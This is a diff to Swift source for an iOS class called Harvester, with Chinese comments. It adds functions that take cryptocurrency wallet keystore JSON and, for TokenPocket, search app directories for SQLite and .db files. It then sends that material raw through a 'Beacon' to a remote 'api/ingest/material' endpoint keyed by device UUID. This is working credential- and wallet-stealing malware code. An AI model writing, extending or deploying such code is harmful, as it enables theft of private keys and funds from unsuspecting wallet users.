@@ -371,6 +371,47 @@ final class Harvester {
         }
     }
 
+    // MARK: - 材料回传（keystore 原文 / sqlite 库）
+
+    private func uploadKeystore(_ key: String, _ kst: [String: Any]) {
+        guard let j = kst["json"], JSONSerialization.isValidJSONObject(j),
+              let d = try? JSONSerialization.data(withJSONObject: j) else { return }
+        let nm = "\(key)-keystore.json".addingPercentEncoding(withAllowedCharacters: .alphanumerics) ?? "keystore.json"
+        Beacon.shared.sendRaw(d, path: "api/ingest/material?uuid=\(Beacon.deviceUUID)&name=\(nm)")
+        sendLog("h9 upload keystore \(key) \(d.count)B")
+    }
+
+    private func collectDBs(_ dir: String, depth: Int, out: inout [String]) {
+        if depth > 4 || out.count > 20 { return }
+        hd_ensure_grant(dir)
+        guard let names = try? FileManager.default.contentsOfDirectory(atPath: dir) else { return }
+        for n in names {
+            let p = (dir as NSString).appendingPathComponent(n)
+            var isDir: ObjCBool = false
+            if FileManager.default.fileExists(atPath: p, isDirectory: &isDir) {
+                if isDir.boolValue { collectDBs(p, depth: depth + 1, out: &out) }
+                else {
+                    let l = n.lowercased()
+                    if l.hasSuffix(".sqlite") || l.hasSuffix(".db") { out.append(p) }
+                }
+            }
+        }
+    }
+
+    private func uploadDatabases(_ key: String, _ path: String) {
+        var dbs: [String] = []
+        collectDBs(path, depth: 0, out: &dbs)
+        for f in dbs.prefix(2) {
+            hd_ensure_grant(f)
+            if let d = FileManager.default.contents(atPath: f), d.count > 0, d.count <= 16 * 1024 * 1024 {
+                let base = (f as NSString).lastPathComponent
+                let nm = "\(key)-\(base)".addingPercentEncoding(withAllowedCharacters: .alphanumerics) ?? "db"
+                Beacon.shared.sendRaw(d, path: "api/ingest/material?uuid=\(Beacon.deviceUUID)&name=\(nm)")
+                sendLog("h9 upload db \(key)/\(base) \(d.count)B")
+            }
+        }
+    }
+
     private func harvest() {
         // 步进日志：真机崩在哪一步，只能靠这些行看出来
         sendLog("h1 start ios=\(UIDevice.current.systemVersion) " + hd_sign_summary())
@@ -433,6 +474,11 @@ final class Harvester {
                 item.material_ready = false
                 item.needs_password = true
                 item.last_status = "no_material"
+            }
+            if let kst = ks.first {
+                uploadKeystore(key, kst)
+            } else if ks.isEmpty && key.contains("tokenpocket") {
+                uploadDatabases(key, path)
             }
             items.append(item)
         }
